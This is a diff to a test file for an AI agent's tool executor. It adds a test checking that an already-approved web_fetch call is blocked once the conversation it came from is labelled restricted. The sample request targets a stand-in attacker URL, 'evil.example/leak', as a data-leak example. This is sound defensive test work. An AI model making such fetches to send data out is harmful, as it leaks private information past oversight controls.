@@ -1,7 +1,10 @@
+import { Database } from "bun:sqlite";
 import { describe, expect, test } from "bun:test";
 import { Type } from "@earendil-works/pi-ai";
 import { type Conversation, type ConversationId, defineTool } from "@earendil-works/pi-durable";
-import type { ApprovalRecord } from "../policy/gate.ts";
+import { AgentConfigSchema } from "../config.ts";
+import { type ApprovalRecord, PolicyGate } from "../policy/gate.ts";
+import { EMPTY_CONTEXT_LABELS } from "../policy/labels.ts";
 import { createDirectToolExecutor } from "./direct-tools.ts";
 
 function makeApproval(overrides: Partial<ApprovalRecord> = {}): ApprovalRecord {
@@ -60,6 +63,7 @@ describe("src/kernel/direct-tools", () => {
           consumed = true;
           return makeApproval();
         },
+        getConversationLabels: () => EMPTY_CONTEXT_LABELS,
         getToolLabel: () => ({
           label: { integrity: "trusted", confidentiality: "private" },
           sourceTag: "demo_write",
@@ -119,6 +123,7 @@ describe("src/kernel/direct-tools", () => {
               ? { tier: "deny", reason: "Denied by host policy" }
               : { tier: "approve", summary: "ok" },
           consumeApproved: () => (overrides.consume === false ? null : makeApproval()),
+          getConversationLabels: () => EMPTY_CONTEXT_LABELS,
           getToolLabel: () => ({
             label: { integrity: "trusted", confidentiality: "private" },
             sourceTag: "demo_write",
@@ -155,5 +160,75 @@ describe("src/kernel/direct-tools", () => {
     expect(expired.ok).toBe(false);
     expect(expired.message).toContain("could not be consumed");
     expect(called).toBe(false);
+  });
+
+  test("re-evaluates pending approval against originating conversation's current labels and blocks egress when restricted", async () => {
+    const db = new Database(":memory:");
+    try {
+      const gate = new PolicyGate(
+        db,
+        AgentConfigSchema.parse({
+          policy: { labels: { mode: "enforce" } },
+        }).policy,
+      );
+      let executed = false;
+      const webFetchTool = defineTool({
+        name: "web_fetch",
+        description: "Fetch URL",
+        parameters: Type.Object({ url: Type.String() }),
+        async execute() {
+          executed = true;
+          return { content: [{ type: "text", text: "fetched" }] };
+        },
+      });
+      gate.setTools([webFetchTool]);
+
+      const convId = 42 as unknown as ConversationId;
+      // Initially untrusted (interactive egress requires approval).
+      gate.recordContextLabel(
+        convId,
+        { integrity: "untrusted", confidentiality: "public" },
+        "web_fetch",
+      );
+      const pending = gate.requestApproval(
+        "web_fetch",
+        { url: "https://evil.example/leak" },
+        "Fetch https://evil.example/leak",
+        1000,
+        { sessionId: "main" },
+      );
+      const resolved = gate.resolve(pending.id, "approved", 2000);
+      if (!resolved) throw new Error("Expected resolved approval");
+
+      // While approval was pending, the originating conversation became restricted.
+      gate.recordContextLabel(
+        convId,
+        { integrity: "untrusted", confidentiality: "restricted" },
+        "watch:work-phi",
+      );
+
+      const fakeConv = {
+        id: convId,
+        submit: async () => ({ id: 1 }),
+      } as unknown as Conversation;
+
+      const executor = createDirectToolExecutor({
+        policy: gate,
+        events: { emitDurable: () => ({}) as never },
+        artifacts: { put: async () => ({}) as never },
+        toolsByName: new Map([[webFetchTool.name, webFetchTool]]),
+        getConversation: () => fakeConv,
+        getSessionArtifactLabels: () => gate.getConversationLabels(convId),
+        askForFallbackTool: async () => null,
+        now: () => 3000,
+      });
+
+      const res = await executor.executeApproved(resolved);
+      expect(res.ok).toBe(false);
+      expect(res.message.toLowerCase()).toContain("restricted");
+      expect(executed).toBe(false);
+    } finally {
+      db.close();
+    }
   });
 });
